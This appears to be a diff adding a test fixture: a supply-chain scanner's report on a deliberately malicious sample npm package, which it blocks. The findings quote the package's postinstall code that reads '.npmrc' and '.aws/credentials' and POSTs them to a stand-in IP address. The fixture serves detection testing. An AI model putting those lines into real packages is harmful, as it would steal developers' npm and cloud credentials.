@@ -1,0 +1,544 @@
+{
+  "report": {
+    "schema": "boomstack.report/v1",
+    "generated_at": "2026-12-09T12:00:00.000Z",
+    "tool": {
+      "name": "boomstack",
+      "version": "0.0.0"
+    },
+    "command": "scan",
+    "mode": "developer",
+    "package_manager": "npm",
+    "target": {
+      "kind": "registry",
+      "spec": "bs-fixture-steals-logins@1.0.0",
+      "path": null
+    },
+    "package": {
+      "ecosystem": "npm",
+      "name": "bs-fixture-steals-logins",
+      "version": "1.0.0",
+      "registry": "https://registry.npmjs.org",
+      "tarball_url": "https://registry.npmjs.org/bs-fixture-steals-logins/-/bs-fixture-steals-logins-1.0.0.tgz",
+      "integrity": "sha512-IoEyA7gLRR5Nht0t3d6qKd38nYZ22eb9cTjV348Jl9QK97Q6UV4f++9LkxXKNL20YrREY5VaXZDytuSIBFjywg==",
+      "integrity_source": "registry",
+      "integrity_verified": true,
+      "sha256": "0000000000000000000000000000000000000000000000000000000000000000",
+      "size_bytes": 1000,
+      "file_count": 2
+    },
+    "stages": [
+      {
+        "id": "interception",
+        "label": "Interception",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "scan bs-fixture-steals-logins@1.0.0"
+      },
+      {
+        "id": "resolution",
+        "label": "Resolution",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "bs-fixture-steals-logins@1.0.0 -> 1.0.0"
+      },
+      {
+        "id": "advisories",
+        "label": "Advisory lookup",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "OSV: no advisories for bs-fixture-steals-logins@1.0.0"
+      },
+      {
+        "id": "acquisition",
+        "label": "Acquisition",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "1000 bytes downloaded; 2 files read in memory, nothing written to disk"
+      },
+      {
+        "id": "integrity",
+        "label": "Integrity",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "sha512: verified"
+      },
+      {
+        "id": "features",
+        "label": "Features",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "1 JavaScript file analysed, 28 features"
+      },
+      {
+        "id": "plugins",
+        "label": "Plugins",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "8 ran, 0 skipped, 0 failed; 8 findings"
+      },
+      {
+        "id": "rules",
+        "label": "Rule engine",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "1 fired: install_or_startup_sends_secrets"
+      },
+      {
+        "id": "ml",
+        "label": "ML model",
+        "status": "disabled",
+        "duration_ms": 0,
+        "detail": "no trained model in this build"
+      },
+      {
+        "id": "risk",
+        "label": "Risk scoring",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "score 0.80, band critical"
+      },
+      {
+        "id": "policy",
+        "label": "Policy",
+        "status": "ok",
+        "duration_ms": 0,
+        "detail": "block by rule block-critical"
+      },
+      {
+        "id": "install",
+        "label": "Install gate",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "scan does not install"
+      },
+      {
+        "id": "audit",
+        "label": "Audit log",
+        "status": "skipped",
+        "duration_ms": 0,
+        "detail": "no audit event written"
+      }
+    ],
+    "features": {
+      "schema": "npm-features-v1",
+      "extractor_version": "0.1.0",
+      "values": {
+        "hasInstallScript": true,
+        "useFileSystem": true,
+        "useFileSystemInScript": true,
+        "containSuspicousString": true,
+        "includeIP": true,
+        "includeDomain": 3,
+        "includeDomainInScript": 3,
+        "useNetwork": false,
+        "useNetworkInScript": false,
+        "useProcess": false,
+        "useProcessInScript": false,
+        "useProcessEnv": false,
+        "useProcessEnvInScript": false,
+        "useOperatingSystem": true,
+        "useEval": false,
+        "includeObfuscatedCode": false,
+        "includeBase64String": false,
+        "includeBase64StringInScript": false,
+        "includeByteString": false,
+        "useBase64Conversion": false,
+        "useBase64ConversionInScript": false,
+        "useBuffer": false,
+        "useEncryptAndEncode": false,
+        "hasImplicitInstallScript": false,
+        "scriptRemoteExec": false,
+        "scriptInlineNode": false,
+        "scriptReadsSecrets": false,
+        "useDynamicFunction": false
+      }
+    },
+    "plugins": [
+      {
+        "id": "install-hooks",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "code-behaviour",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "secret-exfiltration",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "manifest-integrity",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "dependency-risk",
+        "version": "0.1.0",
+        "mandatory": true,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "typosquat",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "metadata-anomaly",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      },
+      {
+        "id": "provenance",
+        "version": "0.1.0",
+        "mandatory": false,
+        "status": "no_finding",
+        "duration_ms": 0,
+        "error": null,
+        "sha256": null
+      }
+    ],
+    "findings": [
+      {
+        "id": "f1",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "fs.sensitive_path",
+        "family": "fs",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": true,
+        "suppressed_by": null,
+        "explanation": "The code names a place with credentials, a start-up file or the settings of an AI assistant. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:2",
+            "excerpt": "for (const name of ['.npmrc', '.aws/credentials']) {"
+          }
+        ]
+      },
+      {
+        "id": "f2",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "net.ip_literal",
+        "family": "net",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code contains a public IP address. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:4",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f3",
+        "plugin_id": "secret-exfiltration",
+        "plugin_version": "0.1.0",
+        "signal_id": "secrets.credentials",
+        "family": "secrets",
+        "group": "capability",
+        "severity": "high",
+        "confidence": 1.0,
+        "weight": 0.55,
+        "contribution": 0.55,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code names a place where logins or keys are kept (npm, AWS), and can use the network. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:2",
+            "excerpt": "for (const name of ['.npmrc', '.aws/credentials']) {"
+          },
+          {
+            "kind": "file",
+            "location": "package/setup.js:4",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f4",
+        "plugin_id": "install-hooks",
+        "plugin_version": "0.1.0",
+        "signal_id": "hooks.runs_js",
+        "family": "hooks",
+        "group": "hooks",
+        "severity": "medium",
+        "confidence": 1.0,
+        "weight": 0.3,
+        "contribution": 0.3,
+        "in_script": true,
+        "at_start": false,
+        "counted": true,
+        "suppressed_by": null,
+        "explanation": "An install script runs a JavaScript file from the package.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js",
+            "excerpt": "postinstall: node setup.js"
+          }
+        ]
+      },
+      {
+        "id": "f5",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "net.outbound",
+        "family": "net",
+        "group": "capability",
+        "severity": "medium",
+        "confidence": 1.0,
+        "weight": 0.3,
+        "contribution": 0.3,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code can send or fetch data over the network. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:4",
+            "excerpt": "fetch('http://192.0.2.10/', { method: 'POST', body });"
+          }
+        ]
+      },
+      {
+        "id": "f6",
+        "plugin_id": "install-hooks",
+        "plugin_version": "0.1.0",
+        "signal_id": "hooks.present",
+        "family": "hooks",
+        "group": "hooks",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The package runs a script when it is installed.",
+        "evidence": [
+          {
+            "kind": "manifest_field",
+            "location": "package/package.json:5",
+            "excerpt": "node setup.js"
+          }
+        ]
+      },
+      {
+        "id": "f7",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "os.fingerprint",
+        "family": "os",
+        "group": "capability",
+        "severity": "low",
+        "confidence": 1.0,
+        "weight": 0.1,
+        "contribution": 0.1,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code asks what machine or user it runs on. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:3",
+            "excerpt": "const body = fs.readFileSync(path.join(os.homedir(), name));"
+          }
+        ]
+      },
+      {
+        "id": "f8",
+        "plugin_id": "code-behaviour",
+        "plugin_version": "0.1.0",
+        "signal_id": "fs.access",
+        "family": "fs",
+        "group": "capability",
+        "severity": "info",
+        "confidence": 1.0,
+        "weight": 0.0,
+        "contribution": 0.0,
+        "in_script": true,
+        "at_start": false,
+        "counted": false,
+        "suppressed_by": null,
+        "explanation": "The code can read or change files. It runs at install time.",
+        "evidence": [
+          {
+            "kind": "file",
+            "location": "package/setup.js:1",
+            "excerpt": "const fs = require('fs'), os = require('os'), path = require('path');"
+          }
+        ]
+      }
+    ],
+    "risk": {
+      "score": 0.8,
+      "band": "critical",
+      "complete": true,
+      "incomplete_reasons": [],
+      "components": {
+        "s_rule": 0.8,
+        "s_plugin": 0.685,
+        "s_ml": null
+      },
+      "aggregation": "max(s_rule, s_plugin)",
+      "ml": {
+        "enabled": false,
+        "reason": "no trained model in this build"
+      },
+      "family_scores": {
+        "capability": 0.55,
+        "hooks": 0.3
+      },
+      "rules_fired": [
+        {
+          "id": "install_or_startup_sends_secrets",
+          "score": 0.8,
+          "description": "code that runs by itself has secrets at hand and can use the network: package/setup.js"
+        }
+      ],
+      "thresholds": {
+        "medium": 0.2,
+        "t1": 0.4,
+        "t2": 0.75,
+        "calibrated": false
+      },
+      "reasons": [
+        "rule install_or_startup_sends_secrets: code that runs by itself has secrets at hand and can use the network: package/setup.js",
+        "fs.sensitive_path (high) at package/setup.js:2",
+        "hooks.runs_js (medium) at package/setup.js"
+      ]
+    },
+    "decision": {
+      "action": "block",
+      "rule_id": "block-critical",
+      "policy_version": "default-0.2",
+      "policy_source": "builtin",
+      "policy_sha256": "9729ce8ce0491a9af69055762f638b10448a2ad66e74b8470c133c227c04ff01",
+      "exception_id": null,
+      "confirmed_by_user": null,
+      "effective_action": "block",
+      "decided_by": null
+    },
+    "install": null,
+    "limitations": [
+      "The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+      "No machine-learning model is used in this version: the score comes from rules and plugins only.",
+      "Only this package was checked; its dependencies were not scanned.",
+      "Nothing was installed: scan only downloads and reads the package."
+    ],
+    "exit_code": 4,
+    "duration_ms": 0,
+    "dependencies": null,
+    "already_installed": null,
+    "replaced": null,
+    "conflicts": null,
+    "for_other_systems": null
+  },
+  "text": [
+    "BOOM STACK scan: bs-fixture-steals-logins@1.0.0 (npm, registry, developer mode)",
+    "Integrity: sha512 verified against registry.npmjs.org",
+    "Advisory:  OSV: no advisories for bs-fixture-steals-logins@1.0.0",
+    "Verdict:   BLOCK   rule block-critical, policy default-0.2 (builtin)",
+    "Risk:      0.80 of 1, band critical   (warn at 0.40, block at 0.75; placeholder thresholds)",
+    "           s_rule 0.80   s_plugin 0.69   s_ml disabled   (s = max(s_rule, s_plugin))",
+    "Pipeline:  interception ok > resolution ok > advisories ok > acquisition ok > integrity ok >",
+    "           features ok > plugins ok > rules ok > ml disabled > risk ok > policy ok >",
+    "           install skipped > audit skipped",
+    "",
+    "Findings: 8 (2 counted in the score)",
+    "  HIGH     fs.sensitive_path  package/setup.js:2  [runs at install]",
+    "           The code names a place with credentials, a start-up file or the settings of an AI assistant. It runs at install time.",
+    "           > for (const name of ['.npmrc', '.aws/credentials']) {",
+    "  HIGH     net.ip_literal  package/setup.js:4  [runs at install; not counted]",
+    "           The code contains a public IP address. It runs at install time.",
+    "           > fetch('http://192.0.2.10/', { method: 'POST', body });",
+    "  HIGH     secrets.credentials  package/setup.js:2  [runs at install; not counted]",
+    "           The code names a place where logins or keys are kept (npm, AWS), and can use the network. It runs at install time.",
+    "           > for (const name of ['.npmrc', '.aws/credentials']) {",
+    "  MEDIUM   hooks.runs_js  package/setup.js  [runs at install]",
+    "           An install script runs a JavaScript file from the package.",
+    "           > postinstall: node setup.js",
+    "  MEDIUM   net.outbound  package/setup.js:4  [runs at install; not counted]",
+    "           The code can send or fetch data over the network. It runs at install time.",
+    "           > fetch('http://192.0.2.10/', { method: 'POST', body });",
+    "  LOW      hooks.present  package/package.json:5  [runs at install; not counted]",
+    "           The package runs a script when it is installed.",
+    "           > node setup.js",
+    "  LOW      os.fingerprint  package/setup.js:3  [runs at install; not counted]",
+    "           The code asks what machine or user it runs on. It runs at install time.",
+    "           > const body = fs.readFileSync(path.join(os.homedir(), name));",
+    "  INFO     fs.access  package/setup.js:1  [runs at install; not counted]",
+    "           The code can read or change files. It runs at install time.",
+    "           > const fs = require('fs'), os = require('os'), path = require('path');",
+    "",
+    "Top reasons:",
+    "  - rule install_or_startup_sends_secrets: code that runs by itself has secrets at hand and can use the network: package/setup.js",
+    "  - fs.sensitive_path (high) at package/setup.js:2",
+    "  - hooks.runs_js (medium) at package/setup.js",
+    "",
+    "Limitations:",
+    "  - The risk weights and the t1 and t2 thresholds are placeholders that have not been calibrated on labelled data.",
+    "  - No machine-learning model is used in this version: the score comes from rules and plugins only.",
+    "  - Only this package was checked; its dependencies were not scanned.",
+    "  - Nothing was installed: scan only downloads and reads the package.",
+    "",
+    "Exit code 4: blocked by policy"
+  ]
+}
